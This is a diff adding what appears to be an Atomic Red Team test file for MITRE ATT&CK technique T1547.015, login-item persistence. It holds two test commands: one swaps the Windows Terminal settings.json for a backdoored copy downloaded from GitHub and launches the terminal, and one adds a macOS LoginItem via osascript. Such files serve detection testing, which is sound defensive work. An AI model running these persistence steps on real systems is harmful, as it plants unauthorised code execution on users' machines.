@@ -1,0 +1,19 @@
+{
+  "ID": "T1547.015",
+  "Title": "Boot or Logon Autostart Execution: Login Items",
+  "Description": "This technique covers abusing application login item or startup configuration mechanisms, such as modifying Windows Terminal settings or adding macOS LoginItems via AppleScript, to automatically execute an attacker-specified program when a user logs in.",
+  "atomic_tests": [
+    {
+      "title": "Persistence by modifying Windows Terminal profile",
+      "auto_generated_guid": "ec5d76ef-82fe-48da-b931-bdb25a62bc65",
+      "description": "Replaces the Windows Terminal settings.json file with a backdoored version and launches Windows Terminal to trigger the payload.",
+      "command": "mv #{settings_json_def} #{settings_json_tmp}\nInvoke-WebRequest \"https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.015/src/settings.json?raw=true\" -OutFile \"#{settings_json_def}\"\nwt.exe\n"
+    },
+    {
+      "title": "Add macOS LoginItem using Applescript",
+      "auto_generated_guid": "716e756a-607b-41f3-8204-b214baf37c1d",
+      "description": "Runs an AppleScript via osascript to add a new LoginItem for the current user that launches Safari.app at logon.",
+      "command": "osascript #{scriptfile}\n"
+    }
+  ]
+}
